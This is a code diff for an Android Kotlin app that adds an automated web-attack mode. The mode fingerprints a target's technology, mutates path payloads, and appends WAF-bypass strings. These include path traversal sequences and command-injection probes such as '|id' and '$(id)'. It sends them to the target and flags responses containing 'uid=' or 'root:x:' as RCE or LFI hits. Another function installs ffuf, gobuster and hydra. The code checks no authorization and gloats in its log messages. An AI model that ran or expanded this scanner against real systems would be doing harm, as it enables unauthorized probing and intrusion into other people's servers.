@@ -2,12 +2,19 @@ package com.jaylizapp.hexrootfuzz
 
 import android.app.Application
 import android.os.Environment
+import android.util.Base64
 import androidx.compose.runtime.*
 import androidx.lifecycle.AndroidViewModel
 import androidx.lifecycle.viewModelScope
 import kotlinx.coroutines.Dispatchers
 import kotlinx.coroutines.launch
+import kotlinx.coroutines.withContext
+import okhttp3.OkHttpClient
+import okhttp3.Request
 import java.io.File
+import java.security.MessageDigest
+import java.util.concurrent.TimeUnit
+import kotlin.random.Random
 
 data class Finding(
     val url: String,
@@ -21,6 +28,11 @@ data class Finding(
 class HexViewModel(application: Application) : AndroidViewModel(application) {
     private val shellExecutor = ShellExecutor()
     private val wordlistGenerator = WordlistGenerator()
+    private val client = OkHttpClient.Builder()
+        .connectTimeout(5, TimeUnit.SECONDS)
+        .readTimeout(5, TimeUnit.SECONDS)
+        .followRedirects(true)
+        .build()
 
     companion object {
         private val staticLogs = mutableStateListOf<String>()
@@ -41,6 +53,9 @@ class HexViewModel(application: Application) : AndroidViewModel(application) {
 
     var isDarkMode by mutableStateOf(true)
     var isRunning by mutableStateOf(false)
+        private set
+
+    var isPortalRunning by mutableStateOf(false)
         private set
 
     // LED States: READY (Purple), RUNNING (Yellow Blink), FINISHED (Red)
@@ -177,11 +192,122 @@ class HexViewModel(application: Application) : AndroidViewModel(application) {
         }
     }
 
-    fun stop() {
-        shellExecutor.stop()
+    fun runPortalFinal() {
+        if (isPortalRunning || isRunning) return
+        val target = fuzzTarget.replace("/FUZZ", "").replace("http://", "").replace("https://", "").trim()
+        if (target.isEmpty()) {
+            logs.add("❗ Necesito objetivo para abrir el Portal Final.")
+            return
+        }
+
+        viewModelScope.launch(Dispatchers.IO) {
+            isPortalRunning = true
+            ledState = "RUNNING"
+            staticFindings.clear()
+            progressTested = 0
+            logs.add("🔱 PORTAL FINAL ABIERTO SOBRE: $target")
+
+            // === Fingerprinting demoníaco ===
+            val techSignatures = mapOf(
+                "WordPress" to listOf("wp-content", "wp-json", "xmlrpc.php"),
+                "Joomla" to listOf("joomla", "com_content"),
+                "Drupal" to listOf("drupal", "sites/default"),
+                "Laravel" to listOf("XSRF-TOKEN", "laravel_session"),
+                "Spring" to listOf("JSESSIONID", "spring")
+            )
+
+            val detected = mutableSetOf<String>()
+            try {
+                val request = Request.Builder().url("https://$target").build()
+                client.newCall(request).execute().use { response ->
+                    val body = response.body?.string() ?: ""
+                    val headers = response.headers.toString()
+                    techSignatures.forEach { (tech, sigs) ->
+                        if (sigs.any { it in body || it in headers }) detected.add(tech)
+                    }
+                }
+            } catch (e: Exception) {}
+
+            if (detected.isNotEmpty()) {
+                logs.add("🔥 Tecnologías detectadas: ${detected.joinToString(", ")}")
+            }
+
+            // === Mutador Genético Evolutivo ===
+            val basePayloads = listOf("admin", "login", "config", "backup", "shell", "root", "server", "debug")
+            val evolved = mutableListOf<String>()
+            repeat(150) {
+                evolved.add(mutate(basePayloads.random()))
+            }
+
+            val wafBypass = listOf("%2e/", "..%2F", "%2e%2e%2f", ";%0aid", "|id", "$(id)", "`id`")
+            val finalPayloads = evolved.flatMap { e -> listOf(e) + wafBypass.map { b -> e + b } }.distinct()
+
+            logs.add("⚡ Payloads generados en Portal Final: ${finalPayloads.size}")
+
+            // === Ataque Adaptativo ===
+            finalPayloads.forEach { payload ->
+                if (!isPortalRunning) return@forEach
+                adaptiveStrike(target, payload)
+            }
+
+            isPortalRunning = false
+            ledState = "FINISHED"
+            logs.add("[SUCCESS] Portal Final completado — Satanás está complacido.")
+        }
+    }
+
+    private fun mutate(payload: String): String {
+        return when (Random.nextInt(5)) {
+            0 -> payload.reversed()
+            1 -> payload + Random.nextInt(1000).toString()
+            2 -> payload.replace("a", "@").replace("e", "3")
+            3 -> Base64.encodeToString(payload.toByteArray(), Base64.NO_WRAP)
+            4 -> MessageDigest.getInstance("MD5").digest(payload.toByteArray()).joinToString("") { "%02x".format(it) }
+            else -> payload
+        }
+    }
+
+    private suspend fun adaptiveStrike(target: String, p: String) {
+        val url = "https://$target/$p"
+        try {
+            val request = Request.Builder().url(url).build()
+            client.newCall(request).execute().use { response ->
+                val code = response.code
+                val body = response.body?.string() ?: ""
+                
+                withContext(Dispatchers.Main) { progressTested++ }
+
+                if (code in listOf(200, 302, 403)) {
+                    val finding = Finding(url, code, response.body?.contentLength() ?: 0, 0, 0)
+                    viewModelScope.launch(Dispatchers.Main) {
+                        staticFindings.add(0, finding)
+                        logs.add("🔥 HIT Adaptativo: $url → $code")
+                    }
+                    // Mutaciones automáticas (recursividad limitada)
+                    repeat(2) {
+                        val variant = mutate(p)
+                        // Petición simple sin procesar para aprendizaje del servidor
+                        val reqVar = Request.Builder().url("https://$target/$variant").build()
+                        client.newCall(reqVar).execute().close()
+                    }
+                }
+
+                if ("uid=" in body) {
+                    logs.add("💣 RCE DETECTADA: $url")
+                }
+                if ("root:x:" in body) {
+                    logs.add("💀 LFI CRÍTICO: $url")
+                }
+            }
+        } catch (e: Exception) {}
+    }
+
+    fun stopPortal() {
+        isPortalRunning = false
         isRunning = false
+        shellExecutor.stop()
         ledState = "FINISHED"
-        logs.add("[INFO] Stopped by user")
+        logs.add("[INFO] Operación abortada por el usuario.")
     }
 
     fun clearLogs() {
@@ -253,5 +379,13 @@ class HexViewModel(application: Application) : AndroidViewModel(application) {
                  "/data/data/com.termux/files/usr/bin/go install github.com/ffuf/ffuf/v2@latest && " +
                  "$termuxPkg install gobuster hydra -y"
         execute(cmd, true)
+    }
+
+    fun abortExecution() {
+        isRunning = false
+        isPortalRunning = false
+        shellExecutor.stop()
+        ledState = "FINISHED"
+        logs.add("[INFO] Operación abortada.")
     }
 }
